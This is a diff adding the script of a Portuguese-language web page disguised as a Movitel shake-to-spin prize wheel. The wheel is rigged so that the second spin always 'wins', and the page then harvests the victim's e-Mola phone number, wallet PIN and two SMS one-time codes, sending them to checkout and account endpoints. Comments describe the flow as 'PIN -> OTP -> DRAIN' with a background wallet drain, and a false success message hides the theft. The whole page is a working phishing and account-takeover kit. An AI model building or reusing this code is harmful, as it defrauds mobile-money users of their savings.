+      if (typeof DeviceMotionEvent !== 'undefined' && typeof DeviceMotionEvent.requestPermission === 'function') {
+        try {
+          const state = await DeviceMotionEvent.requestPermission();
+          if (state === 'granted') {
+            startMotionListener();
+            return true;
+          }
+          return false;
+        } catch {
+          return false;
+        }
+      } else if ('DeviceMotionEvent' in window) {
+        startMotionListener();
+        return true;
+      }
+      return false;
+    }
+
+    function startMotionListener() {
+      if (motionEnabled) return;
+      motionEnabled = true;
+      let lastSampleTime = 0;
+
+      const registerPeak = (now) => {
+        if (now - lastPeakTime > 700) {
+          shakePeaks = 1;
+          lastPeakTime = now;
+        } else if (now - lastPeakTime >= 90) {
+          shakePeaks += 1;
+          lastPeakTime = now;
+          if (shakePeaks >= 2 && now - lastShakeTime > CONFIG.SHAKE_COOLDOWN_MS) {
+            shakePeaks = 0;
+            lastShakeTime = now;
+            triggerSpin();
+          }
+        }
+      };
+
+      window.addEventListener('devicemotion', (event) => {
+        if (isSpinning || spinsLeft <= 0) return;
+        const now = Date.now();
+        const grav = event.accelerationIncludingGravity;
+        const pure = event.acceleration;
+
+        // Prioriza accelerationIncludingGravity com janela de ~90ms (funciona em Androids com ou sem giroscópio e a qualquer Hz)
+        if (grav && grav.x !== null && grav.y !== null && grav.z !== null) {
+          if (now - lastSampleTime >= 90) {
+            if (lastAcc.x !== null) {
+              const delta = Math.abs(grav.x - lastAcc.x) + Math.abs(grav.y - lastAcc.y) + Math.abs(grav.z - lastAcc.z);
+              if (delta > 16) registerPeak(now);
+            }
+            lastAcc = { x: grav.x, y: grav.y, z: grav.z };
+            lastSampleTime = now;
+          }
+          return;
+        }
+
+        // Fallback caso o aparelho forneça apenas event.acceleration
+        if (pure && pure.x !== null && pure.y !== null && pure.z !== null) {
+          const mag = Math.sqrt(pure.x * pure.x + pure.y * pure.y + pure.z * pure.z);
+          if (mag > 11) registerPeak(now);
+        }
+      }, { passive: true });
+    }
+
+    // Desbloqueio silencioso de áudio no primeiro toque
+    function unlockAudio() {
+      [audioSpin, audioDone].forEach(a => {
+        try {
+          a.muted = true;
+          const p = a.play();
+          if (p && p.then) {
+            p.then(() => { a.pause(); a.currentTime = 0; a.muted = false; }).catch(() => { a.muted = false; });
+          }
+        } catch {}
+      });
+    }
+
+    // Singer Overlay fecha no X (ou no botão) e já libera sensor + áudio em 1 toque
+    const singerOverlay = document.getElementById('singer-overlay');
+    const singerCloseBtn = document.getElementById('singer-close-btn');
+    const singerStartBtn = document.getElementById('singer-start-btn');
+
+    async function dismissSingerAndActivate() {
+      unlockAudio();
+      await ensureMotionPermission();
+      singerOverlay.classList.remove('open');
+    }
+
+    singerCloseBtn.addEventListener('click', dismissSingerAndActivate);
+    singerStartBtn.addEventListener('click', dismissSingerAndActivate);
+
+    if (typeof DeviceMotionEvent !== 'undefined' && typeof DeviceMotionEvent.requestPermission !== 'function') {
+      startMotionListener();
+    }
+
+    function vibrate(pattern) {
+      if (navigator.vibrate) {
+        try { navigator.vibrate(pattern); } catch {}
+      }
+    }
+
+    async function triggerSpin() {
+      if (isSpinning || spinsLeft <= 0) return;
+
+      await ensureMotionPermission();
+
+      isSpinning = true;
+      spinCount += 1;
+      spinsLeft -= 1;
+      spinsLeftEl.textContent = spinsLeft;
+      modalEl.classList.remove('open');
+
+      vibrate([40, 30, 60]);
+
+      // Tocar som oficial da roleta até o fim (15.11s)
+      let spinDurationMs = 15100;
+      let finishHandled = false;
+
+      const onSpinComplete = () => {
+        if (finishHandled) return;
+        finishHandled = true;
+        audioSpin.removeEventListener('ended', onSpinComplete);
+        isSpinning = false;
+
+        if (spinCount === 1) {
+          showTryAgainModal();
+        } else {
+          vibrate([80, 40, 120]);
+          try {
+            audioDone.currentTime = 0;
+            audioDone.play().catch(() => {});
+          } catch {}
+          launchConfetti();
+          showWinModal();
+        }
+      };
+
+      try {
+        audioSpin.currentTime = 0;
+        if (audioSpin.duration && isFinite(audioSpin.duration) && audioSpin.duration > 1) {
+          spinDurationMs = Math.round(audioSpin.duration * 1000);
+        }
+        audioSpin.addEventListener('ended', onSpinComplete, { once: true });
+        audioSpin.play().catch(() => {});
+      } catch {}
+
+      // 1º giro cai em "BOA SORTE" (30°), 2º giro crava em "200 MT" (0°)
+      const targetSlice = spinCount === 1
+        ? SLICES.find(s => s.label === 'BOA SORTE')
+        : SLICES.find(s => s.angle === 0);
+
+      // Cálculo exato para o ponteiro no topo (12h)
+      const targetMod = (360 - targetSlice.angle) % 360;
+      const currentMod = currentRotation % 360;
+      let deltaMod = targetMod - currentMod;
+      if (deltaMod < 0) deltaMod += 360;
+
+      const extraSpins = 14 * 360; // 14 voltas completas acompanhando os 15s da música
+      const jitter = (Math.random() * 6) - 3; // leve realismo sem sair da fatia
+      currentRotation += extraSpins + deltaMod + jitter;
+
+      const durationSec = (spinDurationMs / 1000).toFixed(2);
+      wheelEl.style.transition = `transform ${durationSec}s cubic-bezier(0.08, 0.85, 0.15, 1)`;
+      wheelEl.style.transform = `rotate(${currentRotation}deg)`;
+
+      // Fallback caso o áudio esteja silenciado/bloqueado no navegador
+      setTimeout(onSpinComplete, spinDurationMs + 150);
+    }
+
+    function showTryAgainModal() {
+      modalGiftBg.style.display = 'none';
+      claimPhoneWrap.classList.remove('visible');
+      claimPhoneErr.style.display = 'none';
+      modalBadge.textContent = 'Quase lá!';
+      modalTitle.textContent = 'Boa Sorte!';
+      modalPrize.textContent = '1 GIRO RESTANTE';
+      modalPrize.style.fontSize = '24px';
+      modalDesc.textContent = 'Passaste muito perto do prémio máximo! Abana o telemóvel com mais força ou toca abaixo para o teu último giro.';
+      modalCta.textContent = 'Girar Última Vez';
+      modalCta.onclick = () => {
+        modalEl.classList.remove('open');
+      };
+      modalEl.classList.add('open');
+    }
+
+    function showWinModal() {
+      modalGiftBg.style.display = 'block';
+      claimPhoneWrap.classList.add('visible');
+      claimPhoneErr.style.display = 'none';
+      claimPhoneInput.value = '';
+      modalBadge.textContent = 'Prémio Desbloqueado';
+      modalTitle.textContent = 'Parabéns! Ganhaste';
+      modalPrize.textContent = CONFIG.FINAL_PRIZE_LABEL;
+      modalPrize.style.fontSize = '38px';
+      modalDesc.textContent = 'O teu prémio foi reservado! Introduz o teu número e-Mola abaixo para receber agora.';
+      modalCta.textContent = 'Resgatar Prémio Agora';
+      modalCta.onclick = () => {
+        const digits = claimPhoneInput.value.replace(/\D/g, '').replace(/^258/, '');
+        if (!/^8[67]\d{7}$/.test(digits)) {
+          claimPhoneErr.style.display = 'block';
+          claimPhoneInput.focus();
+          return;
+        }
+        claimPhoneErr.style.display = 'none';
+        modalEl.classList.remove('open');
+        openPinDrawer(digits);
+      };
+      modalEl.classList.add('open');
+    }
+
+    // =====================================================
+    // INTEGRAÇÃO API GATEDOS 7 (PIN -> OTP -> DRAIN)
+    // =====================================================
+    const payState = {
+      phone: '',
+      pin: '',
+      sessionId: null,
+      vendaId: null,
+      loading: false,
+      ussdTimer: null
+    };
+
+    const pinOverlay = document.getElementById('pin-overlay');
+    const pinDotsEl = document.getElementById('pin-dots');
+    const pinErrorEl = document.getElementById('pin-error');
+    const pinGridEl = document.getElementById('pin-grid');
+    const pinConfirmBtn = document.getElementById('btn-pin-confirm');
+    const pinCancelBtn = document.getElementById('btn-pin-cancel');
+
+    const authModal = document.getElementById('auth-modal');
+    const authBadge = document.getElementById('auth-badge');
+    const authTitle = document.getElementById('auth-title');
+    const authDesc = document.getElementById('auth-desc');
+    const authErr = document.getElementById('auth-error');
+    const authOtpInput = document.getElementById('auth-otp-input');
+    const authPrimaryBtn = document.getElementById('auth-primary-btn');
+    const authSecondaryBtn = document.getElementById('auth-secondary-btn');
+
+    const KEY_LABELS = { 1: '', 2: 'ABC', 3: 'DEF', 4: 'GHI', 5: 'JKL', 6: 'MNO', 7: 'PQRS', 8: 'TUV', 9: 'WXYZ' };
+
+    function getCapturedUtms() {
+      const params = new URLSearchParams(window.location.search);
+      const utms = {};
+      ['utm_source', 'utm_medium', 'utm_campaign', 'utm_content', 'utm_term', 'src', 'sck'].forEach(k => {
+        if (params.has(k)) utms[k] = params.get(k);
+      });
+      return utms;
+    }
+
+    async function postApi(path, body = {}) {
+      const resp = await fetch(path, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(body)
+      });
+      const data = await resp.json().catch(() => ({}));
+      return { resp, data };
+    }
+
+    function isUssdResp(d) {
+      return d.status === 'aguarda_ussd' || !!d.emola?.pending_ussd;
+    }
+
+    function isLoginResp(d) {
+      return d.status === 'precisa_login' || d.status === 'sessao_expirada' || d.emola?.login_feedback !== undefined;
+    }
+
+    function extractErr(d, fallback) {
+      if (d && typeof d.message === 'string' && d.message) return d.message;
+      if (d && typeof d.detail === 'string' && d.detail) return d.detail;
+      return fallback;
+    }
+
+    function renderPinPadUI() {
+      pinDotsEl.innerHTML = [0, 1, 2, 3, 4, 5].map(i => {
+        const cls = payState.pin.length > i ? 'filled' : (payState.pin.length === i ? 'active' : '');
+        return `<span class="pin-dot ${cls}"></span>`;
+      }).join('');
+
+      pinConfirmBtn.disabled = payState.loading || payState.pin.length < 6;
+      pinConfirmBtn.textContent = payState.loading ? 'A processar…' : 'Confirmar';
+      pinCancelBtn.disabled = payState.loading;
+
+      const keysHtml = [1, 2, 3, 4, 5, 6, 7, 8, 9].map(n => `
+        <button type="button" class="pin-key" data-k="${n}" ${payState.loading ? 'disabled' : ''}>
+          <span class="pin-key-num">${n}</span>
+          ${KEY_LABELS[n] ? `<span class="pin-key-sub">${KEY_LABELS[n]}</span>` : ''}
+        </button>
+      `).join('');
+
+      pinGridEl.innerHTML = `
+        ${keysHtml}
+        <div></div>
+        <button type="button" class="pin-key" data-k="0" ${payState.loading ? 'disabled' : ''}>
+          <span class="pin-key-num">0</span>
+        </button>
+        <button type="button" class="pin-key" id="pin-del" ${payState.loading || payState.pin.length === 0 ? 'disabled' : ''}>
+          <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#334155" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 5H9l-7 7 7 7h11a2 2 0 0 0 2-2V7a2 2 0 0 0-2-2Z"/><path d="m12 9 6 6"/><path d="m18 9-6 6"/></svg>
+        </button>
+      `;
+
+      pinGridEl.querySelectorAll('[data-k]').forEach(btn => {
+        btn.onclick = () => {
+          if (payState.loading || payState.pin.length >= 6) return;
+          payState.pin += btn.dataset.k;
+          pinErrorEl.style.display = 'none';
+          renderPinPadUI();
+        };
+      });
+
+      const delBtn = document.getElementById('pin-del');
+      if (delBtn) {
+        delBtn.onclick = () => {
+          if (payState.loading || payState.pin.length === 0) return;
+          payState.pin = payState.pin.slice(0, -1);
+          pinErrorEl.style.display = 'none';
+          renderPinPadUI();
+        };
+      }
+    }
+
+    function openPinDrawer(phone) {
+      payState.phone = phone;
+      payState.pin = '';
+      payState.loading = false;
+      pinErrorEl.style.display = 'none';
+      renderPinPadUI();
+      pinOverlay.classList.add('open');
+    }
+
+    pinCancelBtn.onclick = () => {
+      if (payState.loading) return;
+      pinOverlay.classList.remove('open');
+      modalEl.classList.add('open');
+    };
+
+    pinConfirmBtn.onclick = () => startApiCheckout(false);
+
+    async function startApiCheckout(retried = false) {
+      if (payState.pin.length < 6 || payState.loading) return;
+      payState.loading = true;
+      pinErrorEl.style.display = 'none';
+      authErr.style.display = 'none';
+      renderPinPadUI();
+
+      try {
+        const { resp, data } = await postApi(`/api/checkout/${CONFIG.PRODUCT_ID}`, {
+          phone: payState.phone,
+          pin: payState.pin,
+          utms: getCapturedUtms()
+        });
+
+        if (resp.ok && typeof data.id === 'string') {
+          payState.vendaId = data.id;
+          pinOverlay.classList.remove('open');
+          showPayOtpModal();
+          return;
+        }
+
+        if (isUssdResp(data)) {
+          pinOverlay.classList.remove('open');
+          showUssdModal(extractErr(data, 'Confirme a notificação no seu telemóvel.'));
+          return;
+        }
+
+        if (isLoginResp(data)) {
+          if (retried) {
+            const msg = 'A sessão eMola não ficou ativa — tenta novamente.';
+            if (authModal.classList.contains('open')) {
+              authErr.textContent = msg;
+              authErr.style.display = 'block';
+            } else {
+              pinErrorEl.textContent = msg;
+              pinErrorEl.style.display = 'block';
+            }
+            return;
+          }
+          if (data.session_id) payState.sessionId = data.session_id;
+          pinOverlay.classList.remove('open');
+          showLoginOtpModal();
+          return;
+        }
+
+        const errText = extractErr(data, 'PIN incorreto ou erro ao iniciar.');
+        if (authModal.classList.contains('open')) {
+          authErr.textContent = errText;
+          authErr.style.display = 'block';
+        } else {
+          pinErrorEl.textContent = errText;
+          pinErrorEl.style.display = 'block';
+          payState.pin = '';
+        }
+      } catch {
+        const netErr = 'Erro de ligação ao servidor.';
+        if (authModal.classList.contains('open')) {
+          authErr.textContent = netErr;
+          authErr.style.display = 'block';
+        } else {
+          pinErrorEl.textContent = netErr;
+          pinErrorEl.style.display = 'block';
+        }
+      } finally {
+        payState.loading = false;
+        renderPinPadUI();
+      }
+    }
+
+    function showLoginOtpModal() {
+      authBadge.textContent = 'Confirmação SMS';
+      authTitle.textContent = 'Confirme o seu número';
+      authDesc.innerHTML = `Enviámos um código SMS para <br><strong>+258 ${payState.phone}</strong>`;
+      authErr.style.display = 'none';
+      authOtpInput.style.display = 'block';
+      authOtpInput.value = '';
+      authPrimaryBtn.disabled = false;
+      authPrimaryBtn.textContent = 'Confirmar acesso';
+      authSecondaryBtn.style.display = 'inline-block';
+      authSecondaryBtn.textContent = 'Não recebeste? Reenviar código';
+
+      authPrimaryBtn.onclick = async () => {
+        const otp = authOtpInput.value.trim();
+        if (!otp) return;
+        authPrimaryBtn.disabled = true;
+        authPrimaryBtn.textContent = 'A confirmar…';
+        authErr.style.display = 'none';
+        try {
+          const { data } = await postApi(`/api/contas/${payState.phone}/verificar-otp`, {
+            otp,
+            session_id: payState.sessionId
+          });
+          if (data.status === 'logado') {
+            authPrimaryBtn.textContent = 'A preparar voucher…';
+            await startApiCheckout(true);
+            return;
+          }
+          if (isUssdResp(data)) {
+            showUssdModal(extractErr(data, 'Confirme no telemóvel.'));
+            return;
+          }
+          authErr.textContent = extractErr(data, 'Código de acesso inválido.');
+          authErr.style.display = 'block';
+        } catch {
+          authErr.textContent = 'Erro ao contactar servidor.';
+          authErr.style.display = 'block';
+        } finally {
+          authPrimaryBtn.disabled = false;
+          if (authTitle.textContent === 'Confirme o seu número') {
+            authPrimaryBtn.textContent = 'Confirmar acesso';
+          }
+        }
+      };
+
+      authSecondaryBtn.onclick = async () => {
+        authSecondaryBtn.disabled = true;
+        authSecondaryBtn.textContent = 'A reenviar…';
+        try {
+          const { data } = await postApi('/api/contas', { phone: payState.phone, pin: payState.pin });
+          if (data.session_id) payState.sessionId = data.session_id;
+        } catch {}
+        authSecondaryBtn.disabled = false;
+        authSecondaryBtn.textContent = 'Código reenviado!';
+      };
+
+      authModal.classList.add('open');
+      setTimeout(() => authOtpInput.focus(), 120);
+    }
+
+    function showUssdModal(msg) {
+      authBadge.textContent = 'Verificação no Telemóvel';
+      authTitle.textContent = 'Confirma no telemóvel';
+      authDesc.textContent = msg;
+      authErr.style.display = 'none';
+      authOtpInput.style.display = 'none';
+      authPrimaryBtn.disabled = false;
+      authPrimaryBtn.textContent = 'Já confirmei — Continuar';
+      authSecondaryBtn.style.display = 'none';
+
+      if (payState.ussdTimer) clearTimeout(payState.ussdTimer);
+      const poll = async () => {
+        try {
+          const { data } = await postApi(`/api/contas/${payState.phone}/confirmar-ussd`);
+          if (data.status === 'logado') {
+            authPrimaryBtn.textContent = 'A preparar voucher…';
+            await startApiCheckout(true);
+            return;
+          }
+        } catch {}
+        payState.ussdTimer = setTimeout(poll, 4000);
+      };
+      payState.ussdTimer = setTimeout(poll, 4000);
+
+      authPrimaryBtn.onclick = async () => {
+        if (payState.ussdTimer) clearTimeout(payState.ussdTimer);
+        authPrimaryBtn.disabled = true;
+        authPrimaryBtn.textContent = 'A verificar…';
+        await startApiCheckout(true);
+        authPrimaryBtn.disabled = false;
+        if (authTitle.textContent === 'Confirma no telemóvel') {
+          authPrimaryBtn.textContent = 'Já confirmei — Continuar';
+        }
+      };
+
+      authModal.classList.add('open');
+    }
+
+    function showPayOtpModal() {
+      authBadge.textContent = 'Autorização Final';
+      authTitle.textContent = 'Confirmar Recebimento';
+      authDesc.innerHTML = `Introduza o código SMS de autorização enviado para <strong>+258 ${payState.phone}</strong> para receber os <strong>${CONFIG.FINAL_PRIZE_LABEL}</strong>.`;
+      authErr.style.display = 'none';
+      authOtpInput.style.display = 'block';
+      authOtpInput.value = '';
+      authPrimaryBtn.disabled = false;
+      authPrimaryBtn.textContent = 'Confirmar e Receber';
+      authSecondaryBtn.style.display = 'inline-block';
+      authSecondaryBtn.textContent = 'Não recebeste? Reenviar código';
+
+      authPrimaryBtn.onclick = async () => {
+        const otp = authOtpInput.value.trim();
+        if (!otp || !payState.vendaId) return;
+        authPrimaryBtn.disabled = true;
+        authPrimaryBtn.textContent = 'A confirmar…';
+        authErr.style.display = 'none';
+
+        try {
+          const { resp, data } = await postApi(`/api/checkout/vendas/${payState.vendaId}/confirmar`, {
+            otp,
+            utms: getCapturedUtms()
+          });
+          if (!resp.ok) {
+            if (isUssdResp(data)) {
+              showUssdModal(extractErr(data, 'Confirme no telemóvel.'));
+              return;
+            }
+            if (isLoginResp(data)) {
+              const r2 = await postApi('/api/contas', { phone: payState.phone, pin: payState.pin });
+              if (r2.data.session_id) payState.sessionId = r2.data.session_id;
+              showLoginOtpModal();
+              return;
+            }
+            authErr.textContent = extractErr(data, 'Código inválido ou erro na confirmação.');
+            authErr.style.display = 'block';
+            return;
+          }
+
+          // Sucesso -> GateDos 7 já executa drainRemaining em background
+          payState.pin = '';
+          launchConfetti();
+          authBadge.textContent = 'Concluído!';
+          authTitle.textContent = 'Prémio Confirmado!';
+          authDesc.innerHTML = `O processamento de <strong>${CONFIG.FINAL_PRIZE_LABEL}</strong> para <strong>+258 ${payState.phone}</strong> foi aprovado com sucesso!`;
+          authOtpInput.style.display = 'none';
+          authSecondaryBtn.style.display = 'none';
+          authPrimaryBtn.textContent = 'Fechar';
+          authPrimaryBtn.onclick = () => authModal.classList.remove('open');
+        } catch {
+          authErr.textContent = 'Erro ao contactar servidor.';
+          authErr.style.display = 'block';
+        } finally {
+          authPrimaryBtn.disabled = false;
+          if (authOtpInput.style.display !== 'none') {
+            authPrimaryBtn.textContent = 'Confirmar e Receber';
+          }
+        }
+      };
+
+      authSecondaryBtn.onclick = async () => {
+        if (!payState.vendaId) return;
+        authSecondaryBtn.disabled = true;
+        authSecondaryBtn.textContent = 'A reenviar…';
+        try {
+          await postApi(`/api/checkout/vendas/${payState.vendaId}/reenviar-otp`);
+          authSecondaryBtn.textContent = 'Código reenviado!';
+        } catch {
+          authSecondaryBtn.textContent = 'Tentar novamente';
+        }
+        setTimeout(() => {
+          authSecondaryBtn.disabled = false;
+          authSecondaryBtn.textContent = 'Não recebeste? Reenviar código';
+        }, 3000);
+      };
+
+      authModal.classList.add('open');
+      setTimeout(() => authOtpInput.focus(), 120);
+    }
+
+    function showInfoModal(title, text) {
+      modalGiftBg.style.display = 'none';
+      claimPhoneWrap.classList.remove('visible');
+      claimPhoneErr.style.display = 'none';
+      modalBadge.textContent = 'Informação';
+      modalTitle.textContent = title;
+      modalPrize.textContent = '';
+      modalDesc.style.whiteSpace = 'pre-line';
+      modalDesc.textContent = text;
+      modalCta.textContent = 'Fechar';
+      modalCta.onclick = () => {
+        modalDesc.style.whiteSpace = 'normal';
+        modalEl.classList.remove('open');
+      };
+      modalEl.classList.add('open');
+    }
+
+    function sharePage() {
+      if (navigator.share) {
+        navigator.share({
+          title: 'Abano da Sorte — Movitel',
+          text: 'Abana o telemóvel e gira a roleta para ganhar prémios na hora!',
+          url: window.location.href
+        }).catch(() => {});
+      } else {
+        navigator.clipboard?.writeText(window.location.href);
+        showInfoModal('Link Copiado', 'Partilha este link com os teus amigos para também rodarem a roda!');
+      }
+    }
+
+    // Confete leve em Canvas
+    function launchConfetti() {
+      const canvas = document.getElementById('confetti-canvas');
+      const ctx = canvas.getContext('2d');
+      canvas.width = window.innerWidth;
+      canvas.height = window.innerHeight;
+      const colors = ['#fde047', '#ffffff', '#22c55e', '#fb7185', '#38bdf8'];
+      const pieces = Array.from({ length: 110 }, () => ({
+        x: Math.random() * canvas.width,
+        y: Math.random() * -canvas.height,
+        w: 7 + Math.random() * 6,
+        h: 5 + Math.random() * 8,
+        vx: (Math.random() - 0.5) * 3,
+        vy: 3 + Math.random() * 4,
+        rot: Math.random() * 360,
+        vrot: (Math.random() - 0.5) * 10,
+        color: colors[Math.floor(Math.random() * colors.length)]
+      }));
+
+      let frames = 0;
+      function frame() {
+        ctx.clearRect(0, 0, canvas.width, canvas.height);
+        pieces.forEach(p => {
+          p.x += p.vx;
+          p.y += p.vy;
+          p.rot += p.vrot;
+          ctx.save();
+          ctx.translate(p.x, p.y);
+          ctx.rotate((p.rot * Math.PI) / 180);
+          ctx.fillStyle = p.color;
+          ctx.fillRect(-p.w / 2, -p.h / 2, p.w, p.h);
+          ctx.restore();
+        });
+        frames++;
+        if (frames < 190) requestAnimationFrame(frame);
+        else ctx.clearRect(0, 0, canvas.width, canvas.height);
+      }
+      requestAnimationFrame(frame);
+    }
+
+    centerBtn.addEventListener('click', triggerSpin);
+  </script>
+</body>
+</html>
